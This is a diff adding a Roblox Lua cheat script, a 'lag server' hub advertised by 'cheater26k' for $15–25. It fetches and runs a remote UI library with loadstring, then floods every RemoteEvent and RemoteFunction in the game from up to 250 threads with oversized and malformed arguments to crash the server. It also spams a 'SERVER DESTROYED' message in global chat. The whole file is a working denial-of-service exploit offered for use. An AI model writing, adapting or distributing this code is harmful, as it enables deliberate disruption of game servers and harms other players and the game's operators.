@@ -1,0 +1,108 @@
+-- // 🔥 LAG SERVER PAID HUB 2025 🔥 --
+-- // by cheater26k - REAL INTENSITY EDITION //
+
+local Rayfield = loadstring(game:HttpGet('https://sirius.menu/rayfield'))()
+
+local Window = Rayfield:CreateWindow({
+    Name = "🔥 Lag Server Paid 🔥",
+    LoadingTitle = "cheater26k Premium",
+    LoadingSubtitle = "by cheater26k",
+    ConfigurationSaving = { Enabled = false },
+    Discord = { Enabled = false },
+    KeySystem = false
+})
+
+local LagTab = Window:CreateTab("🧨 Server Destroyer", nil)
+
+LagTab:CreateLabel("🔥 Most Powerful FE Lag Script 2025 🔥")
+LagTab:CreateLabel("Higher intensity = faster server death")
+
+local spamThreads = {}
+local isLagging = false
+local currentIntensity = 1000  -- начальное значение
+
+local function startLag()
+    if isLagging then return end
+    isLagging = true
+    
+    local remotes = {}
+    for _, v in ipairs(game:GetDescendants()) do
+        if v:IsA("RemoteEvent") or v:IsA("RemoteFunction") then
+            table.insert(remotes, v)
+        end
+    end
+
+    local heavyArgs = {math.huge, -math.huge, 0/0, string.rep("LAG",10000), game, workspace}
+
+    -- Реальное количество потоков зависит от интенсивности
+    local maxThreads = math.floor(currentIntensity / 4)  -- 250 при 1000
+    local actualThreads = math.max(5, maxThreads)
+
+    for i = 1, actualThreads do
+        local thread = task.spawn(function()
+            while task.wait() and isLagging do
+                for _, remote in ipairs(remotes) do
+                    pcall(function()
+                        if remote:IsA("RemoteEvent") then
+                            remote:FireServer(unpack(heavyArgs))
+                        else
+                            remote:InvokeServer(unpack(heavyArgs))
+                        end
+                    end)
+                end
+            end
+        end)
+        table.insert(spamThreads, thread)
+    end
+
+    -- Чат-спам тоже усиливается с интенсивностью
+    task.spawn(function()
+        while isLagging do
+            pcall(function()
+                game:GetService("ReplicatedStorage").DefaultChatSystemChatEvents.SayMessageRequest:FireServer(
+                    "🔥 SERVER DESTROYED BY cheater26k | INTENSITY: "..currentIntensity.." 🔥", "All"
+                )
+            end)
+            task.wait(0.3)
+        end
+    end)
+
+    Rayfield:Notify({Title="LAGGER ON ×"..currentIntensity, Content="Using "..actualThreads.." threads!", Duration=8})
+end
+
+local function stopLag()
+    if not isLagging then return end
+    isLagging = false
+    for _, thread in ipairs(spamThreads) do task.cancel(thread) end
+    spamThreads = {}
+    Rayfield:Notify({Title="Lagger OFF", Content="All threads killed.", Duration=5})
+end
+
+LagTab:CreateToggle({
+    Name = "🔥 Enable ULTRA LAG 🔥",
+    CurrentValue = false,
+    Callback = function(val)
+        if val then startLag() else stopLag() end
+    end,
+})
+
+-- Реально рабочий слайдер 1–1000
+LagTab:CreateSlider({
+    Name = "💀 Lag Intensity (REAL POWER)",
+    Range = {1, 1000},
+    Increment = 10,
+    CurrentValue = 1000,
+    Callback = function(value)
+        currentIntensity = value
+        Rayfield:Notify({Title="Intensity set: "..value, Content="Next activation will use ×"..value.." power!", Duration=4})
+    end
+})
+
+LagTab:CreateButton({Name = "🧹 Clear Chat Spam", Callback = function()
+    game:GetService("StarterGui"):SetCore("ChatMakeSystemMessage", {Text = "[cheater26k]: Chat cleared", Color = Color3.fromRGB(255,0,0)})
+end})
+
+LagTab:CreateLabel("💰 Private Script | Do Not Leak")
+LagTab:CreateLabel("💸 Price: $15–25 USD | 1 184 – 1 974 RUB | 1700–2000 R$")
+
+Rayfield:Notify({Title="cheater26k Hub Loaded!", Content="REAL intensity control 1–1000 ready", Duration=10})
